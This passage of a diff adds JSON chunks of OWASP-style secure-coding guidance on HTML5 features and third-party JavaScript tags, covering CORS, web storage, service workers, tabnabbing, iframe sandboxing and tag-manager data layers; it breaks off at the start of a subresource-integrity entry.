+      "text": "- Validate URLs passed to `XMLHttpRequest.open`. Current browsers allow these URLs to be cross domain; this behavior can lead to code injection by a remote attacker. Pay extra attention to absolute URLs.\n- Ensure that URLs responding with `Access-Control-Allow-Origin: *` do not include any sensitive content or information that might aid attacker in further attacks. Use the `Access-Control-Allow-Origin` header only on chosen URLs that need to be accessed cross-domain. Don't use the header for the whole domain.\n- Allow only selected, trusted domains in the `Access-Control-Allow-Origin` header. Prefer allowing specific domains over blocking or allowing any domain (do not use `*` wildcard nor blindly return the `Origin` header content without any checks).\n- Keep in mind that CORS does not prevent the requested data from going to an unauthorized location. It's still important for the server to perform usual [CSRF](Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.md) prevention.\n- While the [Fetch Standard](https://fetch.spec.whatwg.org/#http-cors-protocol) recommends a pre-flight request with the `OPTIONS` verb, current implementations might not perform this request, so it's important that \"ordinary\" (`GET` and `POST`) requests perform any access control necessary.\n- Discard requests received over plain HTTP with HTTPS origins to prevent mixed content bugs.\n- Don't rely only on the Origin header for Access Control checks. Browser always sends this header in CORS requests, but may be spoofed outside the browser. Application-level protocols should be used to protect sensitive data.",
+      "hash": "7e928bcb2cd68e5269396153f0775aea1b9eae79d3ea893aac57cfce32dc0793"
+    },
+    {
+      "sourceId": "html5",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "WebSockets",
+      "chunkId": "html5-004",
+      "text": "- Check out [WebSocket Security Cheat Sheet](WebSocket_Security_Cheat_Sheet.md) to learn about WebSocket specific protections.",
+      "hash": "949ddd0f067ef196d529fec5111f6e897423291795a4a851fd7a1fa8548568f9"
+    },
+    {
+      "sourceId": "html5",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Server-Sent Events",
+      "chunkId": "html5-005",
+      "text": "- Validate URLs passed to the `EventSource` constructor. [Cross-origin connections use CORS](https://html.spec.whatwg.org/multipage/server-sent-events.html#dom-eventsource) and require permission from the event-stream server.\n- As mentioned before, process the messages (`event.data`) as data and never evaluate the content as HTML or script code.\n- Always check the origin attribute of the message (`event.origin`) to ensure the message is coming from a trusted domain. Use an allow-list approach.",
+      "hash": "58af0b0311cc6853aaddbcede02452ac37c609dddc1ef722c40388b73970762d"
+    },
+    {
+      "sourceId": "html5",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Local Storage",
+      "chunkId": "html5-006",
+      "text": "- Also known as Offline Storage, Web Storage. Underlying storage mechanism may vary from one user agent to the next. In other words, any authentication your application requires can be bypassed by a user with local privileges to the machine on which the data is stored. Therefore, it's recommended to avoid storing any sensitive information in local storage where authentication would be assumed.\n- Due to the browser's security guarantees it is appropriate to use local storage where access to the data is not assuming authentication or authorization.\n- Use the object sessionStorage instead of localStorage if persistent storage is not needed. sessionStorage object is available only to that window/tab until the window is closed.\n- A single [Cross Site Scripting](https://owasp.org/www-community/attacks/xss/) can be used to steal all the data in these objects, so again it's recommended not to store sensitive information in local storage.\n- A single [Cross Site Scripting](https://owasp.org/www-community/attacks/xss/) can be used to load malicious data into these objects too, so don't consider objects in these to be trusted.\n- Pay extra attention to \"localStorage.getItem\" and \"setItem\" calls implemented in HTML5 page. It helps in detecting when developers build solutions that put sensitive information in local storage, which can be a severe risk if authentication or authorization to that data is incorrectly assumed.\n- Do not store session identifiers in local storage as the data is always accessible by JavaScript. Cookies can mitigate this risk using the `httpOnly` flag.\n- There is no way to restrict the visibility of an object to a specific path like with the attribute path of HTTP Cookies, every object is shared within an origin and protected with the Same Origin Policy. Avoid hosting multiple applications on the same origin, all of them would share the same localStorage object, use different subdomains instead.",
+      "hash": "dbba4a0a658bb741b07c63183c22c6c5e58b5b13ffc676a7b2db32ddcc8a825f"
+    },
+    {
+      "sourceId": "html5",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Client-side databases",
+      "chunkId": "html5-007",
+      "text": "- Web SQL Database was deprecated by the W3C in 2010 and is **removed from all major browsers**: Chromium dropped support in version 119 (October 2023) and Safari/Firefox never shipped it for third-party origins. Do not use Web SQL. If you specifically need an SQL interface in the browser, prefer running an embedded engine such as the official [SQLite WebAssembly build (`sqlite-wasm`)](https://sqlite.org/wasm/doc/trunk/about.md), backed by IndexedDB or the Origin Private File System (OPFS) for persistence.\n- The current standard for client-side structured storage is **[IndexedDB](https://developer.mozilla.org/en-US/docs/Web/API/IndexedDB_API)**, a transactional key-value store that has been a W3C Recommendation since 2015 and is supported in all evergreen browsers.\n- Underlying storage mechanisms vary across user agents and operating systems. A user or process with access to the browser profile can read or modify stored data; do not assume IndexedDB provides confidentiality. Avoid storing session tokens, credentials, or other secrets there. If sensitive data must be stored locally, design encryption and key management for the device-access threat. A non-extractable `CryptoKey` restricts Web Crypto export operations, but [does not guarantee protection of persisted keys from device access or prevent hostile scripts from using the key](https://www.w3.org/TR/webcrypto/#security-developers).\n- A single [Cross-Site Scripting](https://owasp.org/www-community/attacks/xss/) vulnerability can read or write any data in IndexedDB; treat its contents as untrusted input on read.\n- Apply the same input validation and output encoding rules to data coming from IndexedDB as you would to data coming from the network.",
+      "hash": "3b149c32ec4e81757fd51df4e6b8c21d221165d14e7bd65a2261ca4d01770913"
+    },
+    {
+      "sourceId": "html5",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Geolocation",
+      "chunkId": "html5-008",
+      "text": "- The [Geolocation API](https://www.w3.org/TR/2021/WD-geolocation-20211124/#security) requires that user agents ask for the user's permission before calculating location. Whether or how this decision is remembered varies from browser to browser. Some user agents require the user to visit the page again in order to turn off the ability to get the user's location without asking, so for privacy reasons, it's recommended to require user input before calling `getCurrentPosition` or `watchPosition`.",
+      "hash": "0c801a4197a9dacfee8d45614da66877ce08b7fbce0543cad9cc7d4bc32c7fa6"
+    },
+    {
+      "sourceId": "html5",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Web Workers",
+      "chunkId": "html5-009",
+      "text": "- Web Workers are allowed to use `XMLHttpRequest` object to perform in-domain and Cross Origin Resource Sharing requests. See relevant section of this Cheat Sheet to ensure CORS security.\n- While Web Workers don't have access to DOM of the calling page, malicious Web Workers can use excessive CPU for computation, leading to Denial of Service condition or abuse Cross Origin Resource Sharing for further exploitation. Ensure code in all Web Workers scripts is not malevolent. Don't allow creating Web Worker scripts from user supplied input.\n- Validate messages exchanged with a Web Worker. Do not try to exchange snippets of JavaScript for evaluation e.g. via `eval()` as that could introduce a [DOM Based XSS](DOM_based_XSS_Prevention_Cheat_Sheet.md) vulnerability.",
+      "hash": "d0df2e59cf1d11e0f1116e534c246873c66528dcadcc06556ac3d34a7708dac7"
+    },
+    {
+      "sourceId": "html5",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Tabnabbing",
+      "chunkId": "html5-010",
+      "text": "Attack is described in detail in this [article](https://owasp.org/www-community/attacks/Reverse_Tabnabbing).\n\nTo summarize, it's the capacity to act on parent page's content or location from a newly opened page via the back link exposed by the **opener** JavaScript object instance.\n\nIt applies to an HTML link or a JavaScript `window.open` function using the attribute/instruction `target` to specify a [target loading location](https://www.w3schools.com/tags/att_a_target.asp) that does not replace the current location and then makes the current window/tab available.\n\nTo prevent this issue, the following actions are available:\n\nCut the back link between the parent and the child pages:\n\n- For HTML links:\n    - To cut this back link, add the attribute `rel=\"noopener\"` on the tag used to create the link from the parent page to the child page. This attribute value cuts the link, but depending on the browser, lets referrer information be present in the request to the child page.\n    - To also remove the referrer information use this attribute value: `rel=\"noopener noreferrer\"`.\n- For the JavaScript `window.open` function, add the values `noopener,noreferrer` in the [windowFeatures](https://developer.mozilla.org/en-US/docs/Web/API/Window/open) parameter of the `window.open` function.\n\nAs the behavior using the elements above is different between the browsers, either use an HTML link or JavaScript to open a window (or tab), then use this configuration to maximize the cross supports:\n\n- For [HTML links](https://www.scaler.com/topics/html/html-links/), add the attribute `rel=\"noopener noreferrer\"` to every link.\n- For JavaScript, use this function to open a window (or tab):\n\n```javascript\nfunction openPopup(url, name, windowFeatures = \"\") {\n  const features = [\"noopener\", \"noreferrer\", windowFeatures]\n    .filter(Boolean)\n    .join(\",\");\n  window.open(url, name, features);\n}\n```\n\n- Add the HTTP response header `Referrer-Policy: no-referrer` to every HTTP response sent by the application ([Header Referrer-Policy information](https://owasp.org/www-project-secure-headers/). This configuration will ensure that no referrer information is sent along with requests from the page.\n\nCompatibility matrix:\n\n- [noopener](https://caniuse.com/#search=noopener)\n- [noreferrer](https://caniuse.com/#search=noreferrer)\n- [referrer-policy](https://caniuse.com/#feat=referrer-policy)",
+      "hash": "b157546860a1bc5ca691ddfb17c4e890966564eb174b29e9db9d13e8f5306951"
+    },
+    {
+      "sourceId": "html5",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Sandboxed frames",
+      "chunkId": "html5-011",
+      "text": "- Use the `sandbox` attribute of an `iframe` for untrusted content.\n- The `sandbox` attribute of an `iframe` enables restrictions on content within an `iframe`. The following restrictions are active when the `sandbox` attribute is set:\n    1. All markup is treated as being from a unique origin.\n    2. All forms and scripts are disabled.\n    3. All links are prevented from targeting other browsing contexts.\n    4. All features that trigger automatically are blocked.\n    5. All plugins are disabled.\n\nIt is possible to have a [fine-grained control](https://html.spec.whatwg.org/multipage/iframe-embed-object.html#attr-iframe-sandbox) over `iframe` capabilities using the value of the `sandbox` attribute.\n\n- In old versions of user agents where this feature is not supported, this attribute will be ignored. Use this feature as an additional layer of protection or check if the browser supports sandboxed frames and only show the untrusted content if supported.\n- Apart from this attribute, to prevent Clickjacking attacks and unsolicited framing it is encouraged to use the header `X-Frame-Options` which supports the `deny` and `same-origin` values. Other solutions like framebusting `if(window!==window.top) { window.top.location=location;}` are not recommended.",
+      "hash": "6a142b712c1be8f7bc22686dd066578c5d1b7b41d41980e047d690ec72b028cd"
+    },
+    {
+      "sourceId": "html5",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Credential and Personally Identifiable Information (PII) Input hints",
+      "chunkId": "html5-012",
+      "text": "Form attributes provide input and autofill hints; they are not a guarantee that the browser will avoid storing sensitive values.\n\nFor sensitive fields where autofill is inappropriate, `autocomplete=\"off\"` requests that the browser not remember or prefill the value. However, [browsers may still offer to save and autofill login credentials](https://developer.mozilla.org/en-US/docs/Web/HTML/Reference/Attributes/autocomplete#description). Do not treat this attribute as protection against credential reuse on a shared computer.\n\n```html\n<input type=\"text\" spellcheck=\"false\" autocomplete=\"off\" autocorrect=\"off\" autocapitalize=\"off\">\n```\n\nThese attributes can adjust input assistance, but do not enforce a no-storage policy:\n\n- `spellcheck=\"false\"`\n- `autocomplete=\"off\"`\n- `autocorrect=\"off\"`\n- `autocapitalize=\"off\"`",
+      "hash": "5f78adbc87dc00707a9ab10b7d901457ef3fdad0a46b5273d29d8afe9f3d1d2a"
+    },
+    {
+      "sourceId": "html5",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Offline Applications",
+      "chunkId": "html5-013",
+      "text": "- The HTML5 Application Cache (`<html manifest=\"...\">` and `.appcache` files) has been **removed from all major browsers** (Firefox 85, Chrome 93). Do not use it for new applications and migrate any remaining usage to **Service Workers** with the [Cache API](https://developer.mozilla.org/en-US/docs/Web/API/Cache).\n- Service Workers run on a separate, scriptable thread and intercept network requests for the registered scope. Because they can transparently serve cached responses, they have a significant security impact:\n    - Only register Service Workers from your own origin and **only serve the worker script over HTTPS** with a long-cache-busting filename (e.g. `sw.<hash>.js`).\n    - Validate that the scope of the Service Worker is restricted (use the `scope` option or the `Service-Worker-Allowed` response header) so a compromised worker cannot intercept unrelated paths.\n    - A malicious or compromised Service Worker can intercept requests from the pages it controls. Have a documented recovery process that [updates or unregisters the worker](https://developer.mozilla.org/en-US/docs/Web/API/Service_Worker_API) and removes affected caches. Expiring cached data does not unregister a worker.\n    - Do not put responses containing sensitive data into the Cache API. [`Cache` does not honor HTTP caching headers, and entries do not expire automatically](https://developer.mozilla.org/en-US/docs/Web/API/Cache); service-worker code must explicitly exclude these responses and delete any sensitive entries already stored. Continue sending `Cache-Control: no-store` to control HTTP caches.",
+      "hash": "e58d7a5eb3957686c353ef6825a825a3e6aa88a3676d31a5a19d176ffe40c5d1"
+    },
+    {
+      "sourceId": "html5",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Progressive Enhancements and Graceful Degradation Risks",
+      "chunkId": "html5-014",
+      "text": "- The best practice now is to determine the capabilities that a browser supports and augment with substitutes only for capabilities that are not directly supported. Do not fall back to obsolete browser plugins — Adobe Flash Player reached end-of-life on 31 December 2020 and is removed from all browsers; Java applets, Silverlight, and ActiveX are likewise unsupported. Native HTML5 (`<video>`, `<audio>`, `<canvas>`, WebAssembly) covers these legacy use cases.",
+      "hash": "308a2a4d17d6fad09e411d902441691b763061c40394d10e0a4863f1561751d9"
+    },
+    {
+      "sourceId": "html5",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "HTTP Headers to enhance security",
+      "chunkId": "html5-015",
+      "text": "Consult the project [OWASP Secure Headers](https://owasp.org/www-project-secure-headers/) in order to obtains the list of HTTP security headers that an application should use to enable defenses at browser level.",
+      "hash": "3ed4f5ae4e01929e3053c7671d6de01b1316560652068bb9f7112a65f819b97b"
+    },
+    {
+      "sourceId": "html5",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "References",
+      "chunkId": "html5-016",
+      "text": "- [MDN: Window.postMessage() security concerns](https://developer.mozilla.org/en-US/docs/Web/API/Window/postMessage)\n- [MDN: IndexedDB API](https://developer.mozilla.org/en-US/docs/Web/API/IndexedDB_API)",
+      "hash": "2b61f5db15fe1166e5e955de2dfb7f50ca0f3804562570e0567033f20384c2b6"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Introduction",
+      "chunkId": "third-party-js-001",
+      "text": "Tags, aka marketing tags, analytics tags etc. are small bits of JavaScript on a web page. They can also be HTML image elements when JavaScript is disabled. The reason for them is to collect data on the web user actions and browsing context for use by the web page owner in marketing.\n\nThird party vendor JavaScript tags (hereinafter, **tags**) can be divided into two types:\n\n- User interface tags.\n- Analytic tags.\n\nUser interface tags have to execute on the client because they change the DOM; displaying a dialog or image or changing text etc.\n\nAnalytics tags send information back to a marketing information database; information like what user action was just taken, browser metadata, location information, page metadata etc. The rationale for analytics tags is to provide data from the user's browser DOM to the vendor for some form of marketing analysis. This data can be anything available in the DOM. The data is used for user navigation and clickstream analysis, identification of the user to determine further content to display etc., and various marketing analysis functions.\n\nThe term **host** refers to the original site the user goes to, such as a shopping or news site, that contains or retrieves and executes third party JavaScript tag for marketing analysis of the user actions.",
+      "hash": "0eb9dcf3470c67a4af484625f19d261ca9754222eb8a2f01279c136358b285b5"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Major risks",
+      "chunkId": "third-party-js-002",
+      "text": "The single greatest risk is a compromise of the third party JavaScript server, and the injection of malicious JavaScript into the original tag JavaScript. See [RiskIQ's report of the 2018 Ticketmaster incident](https://www.globenewswire.com/fr/news-release/2018/07/10/1535094/0/en/RiskIQ-Finds-Ticketmaster-Breach-Part-of-Massive-Credit-Card-Skimming-Campaign-Affecting-over-800-e-Commerce-Sites.html).\n\nThe invocation of third-party JS code in a web application requires consideration for 3 risks in particular:\n\n1. The loss of control over changes to the client application,\n2. The execution of arbitrary code on client systems,\n3. The disclosure or leakage of sensitive information to 3rd parties.",
+      "hash": "1f884a86fd452d6d73ccd4ca61a77eb9560e75fd39952d4b038060718c1e69e4"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Risk 1: Loss of control over changes to the client application",
+      "chunkId": "third-party-js-003",
+      "text": "This risk arises from the fact that there is usually no guarantee that the code hosted at the third-party will remain the same as seen from the developers and testers: new features may be pushed in the third-party code at any time, thus potentially breaking the interface or data-flows and exposing the availability of your application to its users/customers.\n\nTypical defenses include, but are not restricted to: in-house script mirroring (to prevent alterations by 3rd parties), sub-resource integrity (to enable browser-level interception) and secure transmission of the third-party code (to prevent modifications while in-transit). See below for more details.",
+      "hash": "434d256d717521a6d4eebeeb954da4bded7bc9e01eb6781b8f80f52afc39d319"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Risk 2: Execution of arbitrary code on client systems",
+      "chunkId": "third-party-js-004",
+      "text": "For original research on vulnerable third-party integrations, see [Randy Westergren's ad-network findings](https://randywestergren.com/widespread-xss-vulnerabilities-ad-network-code-affecting-top-tier-publishers-retailers/).\n\nThis risk arises from the fact that third-party JavaScript code is rarely reviewed by the invoking party prior to its integration into a website/application. As the client reaches the hosting website/application, this third-party code gets executed, thus granting the third-party the exact same privileges that were granted to the user (similar to [XSS attacks](https://owasp.org/www-community/attacks/xss/)).\n\nAny testing performed prior to entering production loses some of its validity, including `AST testing` ([IAST](https://www.veracode.com/security/interactive-application-security-testing-iast), [RAST](https://www.veracode.com/sites/default/files/pdf/resources/whitepapers/what-is-rasp.pdf), [SAST](https://www.sqreen.com/web-application-security/what-is-sast), [DAST](https://www.sqreen.com/web-application-security/what-is-dast), etc.).\n\nWhile it is widely accepted that the probability of having rogue code intentionally injected by the third-party is low, there are still cases of malicious injections in third-party code after the organization's servers were compromised (ex: Yahoo, January 2014).\n\nThis risk should therefore still be evaluated, in particular when the third-party does not show any documentation that it is enforcing better security measures than the invoking organization itself, or at least equivalent. Another example is that the domain hosting the third-party JavaScript code expires because the company maintaining it is bankrupt or the developers have abandoned the project. A malicious actor can then re-register the domain and publish malicious code.\n\nTypical defenses include, but are not restricted to:\n\n- In-house script mirroring (to prevent alterations by 3rd parties),\n- [Sub-resource integrity](https://developer.mozilla.org/en-US/docs/Web/Security/Subresource_Integrity) (to enable browser-level interception),\n- Secure transmission of the third-party code (to prevent modifications while in-transit) and various types of sandboxing. See below for more details.\n- ...",
+      "hash": "e16868c2b94720cb677209e2a5f1e883c948e086caa2ff62dce1f2cf5c91daf7"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Risk 3: Disclosure of sensitive information to 3rd parties",
+      "chunkId": "third-party-js-005",
+      "text": "[ClearSky's original Magecart investigation](https://www.clearskysec.com/magecart/) documents payment-data theft through injected JavaScript.\n\nWhen a third-party script is invoked in a website/application, the browser directly contacts the third-party servers. By default, the request includes all regular HTTP headers. In addition to the originating IP address of the browser, the third-party also obtains other data such as the referrer (in non-https requests) and any cookies previously set by the third-party, for example when visiting another organization's website that also invokes the third-party script.\n\nIn many cases, this grants the third-party primary access to information on the organization's users / customers / clients. Additionally, if the third-party is sharing the script with other entities, it also collects secondary data from all the other entities, thus knowing who the organization's visitors are but also what other organizations they interact with.\n\nA typical case is the current situation with major news/press sites that invoke third-party code (typically for ad engines, statistics and JavaScript APIs): any user visiting any of these websites also informs the 3rd parties of the visit. In many cases, the third-party also gets to know what news articles each individual user is clicking specifically (leakage occurs through the HTTP referrer field) and thus can establish deeper personality profiles.\n\nTypical defenses include, but are not restricted to: in-house script mirroring (to prevent leakage of HTTP requests to 3rd parties). Users can reduce their profiling by random clicking links on leaking websites/applications (such as press/news websites) to reduce profiling. See below for more details.",
+      "hash": "78df8d0ff43884c3e0ad8f547fd5f56f5585ff5df1cecb078f9005251517275b"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Third-party JavaScript Deployment Architectures",
+      "chunkId": "third-party-js-006",
+      "text": "There are three basic deployment mechanisms for **tags**. These mechanisms can be combined with each other.",
+      "hash": "0f5bce705dd8e5170aa75a6fc502a98a02ebddb56e7b93e9ff832d7982d90814"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Vendor JavaScript on page",
+      "chunkId": "third-party-js-007",
+      "text": "This is where the vendor provides the host with the JavaScript and the host puts it on the host page. To be secure the host company must review the code for any vulnerabilities like [XSS attacks](https://owasp.org/www-community/attacks/xss/) or malicious actions such as sending sensitive data from the DOM to a malicious site. This is often difficult because the JavaScript is commonly obfuscated.\n\n```html\n<!-- Some host, e.g. foobar.com, HTML code here -->\n<html>\n<head></head>\n    <body>\n        ...\n        <script type=\"text/javascript\">/* 3rd party vendor javascript here */</script>\n    </body>\n</html>\n```",
+      "hash": "289e582bc4c63c6b763e0ec6a1cd1899a67a66304ebe114c5094606f7b290550"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "JavaScript Request to Vendor",
+      "chunkId": "third-party-js-008",
+      "text": "This is where one or a few lines of code on the host page each request a JavaScript file or URL directly from the vendor site. When the host page is being created, the developer includes the lines of code provided by the vendor that will request the vendor JavaScript. Each time the page is accessed the requests are made to the vendor site for the JavaScript, which then executes on the user browser.\n\n```html\n<!-- Some host, e.g. foobar.com, HTML code here -->`\n<html>\n    <head></head>\n    <body>\n        ...\n        <!-- 3rd party vendor javascript -->\n        <script src=\"https://analytics.vendor.com/v1.1/script.js\"></script>\n        <!-- /3rd party vendor javascript -->\n    </body>\n</html>\n```",
+      "hash": "f0a104e0dfc2da8c0139e4e235d85f8f00eb9b91ea2fb57c763047ba57a30a4a"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Indirect request to Vendor through Tag Manager",
+      "chunkId": "third-party-js-009",
+      "text": "This is where one or a few lines of code on the host page each request a JavaScript file or URL from a tag aggregator or **tag manager** site; not from the JavaScript vendor site. The tag aggregator or tag manager site returns whatever third party JavaScript files that the host company has configured to be returned. Each file or URL request to the tag manager site can return lots of other JavaScript files from multiple vendors.\n\nThe actual content that is returned from the aggregator or manager (i.e. the specific JavaScript files as well as exactly what they do) can be dynamically changed by host site employees using a graphical user interface for development, hosted on the tag manager site that non-technical users can work with, such as the marketing part of the business.\n\nThe changes can be either:\n\n1. Get a different JavaScript file from the third-party vendor for the same request.\n2. Change what DOM object data is read, and when, to send to the vendor.\n\nThe tag manager developer user interface will generate code that does what the marketing functionality requires, basically determining what data to get from the browser DOM and when to get it. The tag manager always returns a **container** JavaScript file to the browser which is basically a set of JavaScript functions that are used by the code generated by the user interface to implement the required functionality.\n\nSimilar to java frameworks that provide functions and global data to the developer, the container JavaScript executes on the browser and lets the business user use the tag manager developer user interface to specify high level functionality without needing to know JavaScript.\n\n```html\n<!-- Some host, e.g. foobar.com, HTML code here -->\n <html>\n   <head></head>\n     <body>\n       ...\n       <!-- Tag Manager -->\n       <script>(function(w, d, s, l, i){\n         w[l] = w[l] || [];\n         w[l].push({'tm.start':new Date().getTime(), event:'tm.js'});\n         var f = d.getElementsByTagName(s)[0],\n         j = d.createElement(s),\n         dl = l != 'dataLayer' ? '&l=' + l : '';\n         j.async=true;\n         j.src='https://tagmanager.com/tm.js?id=' + i + dl;\n         f.parentNode.insertBefore(j, f);\n       })(window, document, 'script', 'dataLayer', 'TM-FOOBARID');</script>\n       <!-- /Tag Manager -->\n   </body>\n</html>`\n```",
+      "hash": "2634e9eb8ad005003aed52aea1cb0607a01b7cdfa405f64f3f7637b88cb5d19d"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Security Problems with requesting Tags",
+      "chunkId": "third-party-js-010",
+      "text": "The previously described mechanisms are difficult to make secure because you can only see the code if you proxy the requests or if you get access to the GUI and see what is configured. The JavaScript is generally obfuscated so even seeing it is usually not useful. It is also instantly deployable because each new page request from a browser executes the requests to the aggregator which gets the JavaScript from the third party vendor. So as soon as any JavaScript files are changed on the vendor, or modified on the aggregator, the next call for them from any browser will get the changed JavaScript. One way to manage this risk is with the *Subresource Integrity* standard described below.",
+      "hash": "02872fbd1ab5c10646b05ae5930f205f735ae4a95bf2b020f407661f389e1d17"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Server Direct Data Layer",
+      "chunkId": "third-party-js-011",
+      "text": "The tag manager developer user interface can be used to create JavaScript that can get data from anywhere in the browser DOM and store it anywhere on the page. This can allow vulnerabilities because the interface can be used to generate code to get unvalidated data from the DOM (e.g. URL parameters) and store it in some page location that would execute JavaScript.\n\nUse a host-defined data layer to limit the data intended for collection. This agreement does not restrict the privileges of JavaScript executing in the page.\n\nThe data layer is either:\n\n1. a DIV object with attribute values that have the marketing or user behavior data that the third-party wants\n2. a set of JSON objects with the same data. Each variable or attribute contains the value of some DOM element or the description of a user action. The data layer is the complete set of values that all vendors need for that page. The data layer is created by the host developers.\n\nWhen specific events happen that the business has defined, a JavaScript handler for that event sends values from the data layer directly to the tag manager server. The tag manager server then sends the data to whatever third party or parties is supposed to get it. The event handler code is created by the host developers using the tag manager developer user interface. The event handler code is loaded from the tag manager servers on every page load.\n\nA data layer is not a sandbox. [Web tag-manager containers can execute custom JavaScript and HTML tags in the browser](https://developers.google.com/tag-platform/learn/sst-fundamentals/2-what-is-sst), so remotely managed event handlers remain part of the page's code trust boundary. Restrict tag-manager publishing access and review changes as application code.\n\nThis requires cooperation between the host, the aggregator or tag manager and the vendors.\n\nThe host developers have to work with the vendor in order to know what type of data the vendor needs to do their analysis. Then the host programmer determines what DOM element will have that data.\n\nThe host developers have to work with the tag manager or aggregator to agree on the protocol to send the data to the aggregator: what URL, parameters, format etc.\n\nThe tag manager or aggregator has to work with the vendor to agree on the protocol to send the data to the vendor: what URL, parameters, format etc. Does the vendor have an API?",
+      "hash": "574fb42566a03873ce4fbc6e733ad143d12760d0a25633a8ab083685c324dedb"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Server Direct Data Layer",
+      "chunkId": "third-party-js-012",
+      "text": "A server-side collector can filter the data sent to vendors and move eligible tags out of the browser. It does not isolate any scripts that still run in the page.\n\nThe data layer can perform any validation of the values, especially values from DOM objects exposed to the user like URL parameters and input fields, if these are required for the marketing analysis.\n\nAn example statement for a corporate standard document is 'The tag JavaScript can only access values in the host data layer. The tag JavaScript can never access a URL parameter.\n\nYou the host page developer have to agree with the third-party vendors or the tag manager what attribute in the data layer will have what value so they can create the JavaScript to read that value.\n\nUser interface tags cannot be made secure using the data layer architecture because their function (or one of their functions) is to change the user interface on the client, not to send data about the user actions.\n\nFor analytics that do not need browser execution, send a fixed event schema through a collector you control and run vendor integrations server-side. [Server-side tagging complements rather than replaces client-side collection](https://developers.google.com/tag-platform/learn/sst-fundamentals/2-what-is-sst). Audit the scripts actually loaded before claiming that only first-party code executes.\n\nThis is also a very scalable solution. Large ecommerce sites can easily have hundreds of thousands of URL and parameter combinations, with different sets of URLs and parameters being included in different marketing analysis campaigns. The marketing logic could have 30 or 40 different vendor tags on a single page.\n\nFor example user actions in pages about specified cities, from specified locations on specified days should send data layer elements 1, 2 and 3. User actions in pages about other cities should send data layer elements 2 and 3 only. Since the event handler code to send data layer data on each page is controlled by the host developers or marketing technologists using the tag manager developer interface, the business logic about when and what data layer elements are sent to the tag manager server, can be changed and deployed in minutes. No interaction is needed with the third parties; they continue getting the data they expect but now it comes from different contexts that the host marketing technologists have chosen.\n\nChanging third party vendors just means changing the data dissemination rules at the tag manager server, no changes are needed in the host code. The data also goes directly only to the tag manager so the execution is fast. The event handler JavaScript does not have to connect to multiple third party sites.",
+      "hash": "8c4f2c745246fe392baafbd9c474fbd90ec6596ce316377575f228b83d418aea"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Indirect Requests",
+      "chunkId": "third-party-js-013",
+      "text": "For indirect requests to tag manager/aggregator sites that offer the GUI to configure the JavaScript, they may also implement:\n\n- Technical controls such as only allowing the JavaScript to access the data layer values, no other DOM element\n- Restricting the tag types deployed on a host site, e.g. disabling of custom HTML tags and JavaScript code\n\nThe host company should also verify the security practices of the tag manager site such as access controls to the tag configuration for the host company. It also can be two-factor authentication.\n\nLetting the marketing folks decide where to get the data they want can result in XSS because they may get it from a URL parameter and put it into a variable that is in a scriptable location on the page.",
+      "hash": "ec6bdfdbf72c80d83cbc0afe32aba4fcb6d6cf8606dabbf7557d0a9848ab1161"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Sandboxing Content",
+      "chunkId": "third-party-js-014",
+      "text": "Both of these tools be used by sites to sandbox/clean DOM data.\n\n- [DOMPurify](https://github.com/cure53/DOMPurify) is a fast, tolerant XSS sanitizer for HTML, MathML and SVG. DOMPurify works with a secure default, but offers a lot of configurability and hooks.\n- [MentalJS](https://github.com/hackvertor/MentalJS) is a JavaScript parser and sandbox. It allow-lists JavaScript code by adding a \"$\" suffix to variables and accessors.",
+      "hash": "bca0ee493e8beb224a50a63fe7aa929f613c893341135b2242a77debe1bdd8fd"
+    },
+    {
+      "sourceId": "third-party-js",
+      "revision": "f9bd7a92563e79f8e2e5c5da727ca0929fe4cd89",
+      "section": "Subresource Integrity",
